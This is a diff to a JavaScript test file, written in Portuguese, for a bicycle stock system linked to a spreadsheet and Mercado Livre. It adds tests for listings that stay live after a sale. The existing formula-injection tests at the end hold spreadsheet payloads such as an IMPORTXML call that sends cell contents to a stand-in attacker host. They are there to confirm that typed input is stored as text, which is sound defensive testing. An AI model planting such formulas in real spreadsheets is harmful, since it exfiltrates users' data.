@@ -183,6 +183,16 @@ rodar('venda cortada, terminada de novo e desfeita: nada da venda fica na linha'
 rodar('vendida, reaberta por correção, vendida de novo com corte e desfeita: vale a planilha, não a primeira venda', g => { g.registrarSaida(VENDA); const a = g.reg(102); g.corrigirRegistro({ id: '102', antes: a, depois: { ...a, status: 'Em estoque', valor: 29900, obs: 'pneu novo' } }); }, g => g.registrarSaida({ ...VENDA, chave: 'v7' }), g => { g.registrarSaida({ ...VENDA, chave: 'v7' }); g.e = erro(() => g.desfazerSaida({ ...desfaz, valor: 29900, obs: 'pneu novo' })); }, g => { const r = g.reg(102); return iguais([g.e, r.status, r.valor, r.obs, r.loja, r.saida], ['', 'Em estoque', 29900, 'pneu novo', '', '']); });
 rodar('trocar o dono e tocar de novo: número e nome da mesma pessoa', nada, g => { const a = g.a = g.reg(102); g.corrigirRegistro({ id: '102', antes: a, depois: { ...a, donoId: '1' } }); }, g => { const a = g.a || g.reg(102); g.e = erro(() => g.corrigirRegistro({ id: '102', antes: a, depois: { ...a, donoId: '1' } })); }, g => iguais([g.e, g.reg(102).donoId, g.reg(102).dono], ['', '1', 'Beatriz Almeida']));
 
+console.log('Y2. vendida e ainda à venda em outro lugar');
+caso('Mercado Livre desconectado com a bike vendida ainda no ar: sai um e-mail dizendo, e um só', () => {
+  const g = comMl(); g.prepararTudo(); g.rodada(5); g.emails.length = 0; g.ml.refresh = 'outra'; g.ml.acesso = 'outro'; g.registrarSaida(VENDA); for (let i = 0; i < 4; i++) g.rodada(40);
+  igual([Object.values(g.ml.itens)[0].status, g.emails.filter(m => /desconectado com 1 anúncio no ar/.test(m.body)).length, g.emails.filter(m => /Não foi possível tirar do ar/.test(m.body)).length], ['active', 1, 1]);
+});
+caso('queda curta do Mercado Livre na hora da venda não vira e-mail, e o anúncio sai', () => {
+  const g = comMl(); g.prepararTudo(); g.rodada(5); g.emails.length = 0; g.semRede = /mercadolibre/; g.registrarSaida(VENDA); g.rodada(5); g.rodada(5); g.semRede = null; g.rodada(5); g.rodada(90);
+  igual([Object.values(g.ml.itens)[0].status, g.emails.length], ['paused', 0]);
+});
+
 console.log('Z. fórmula digitada num campo');
 // =IMPORTXML(...) numa célula mandaria os dados da planilha para fora. Todo texto que alguém digita tem de entrar como texto.
 for (const mau of ['=IMPORTXML("http://mau.com?"&A1,"//a")', '+HYPERLINK("http://mau.com")', '-1+cmd', '@SUM(1)', '\t=1+1', '\n=1+1']) caso('nenhum campo grava ' + JSON.stringify(mau.slice(0, 16)), () => {
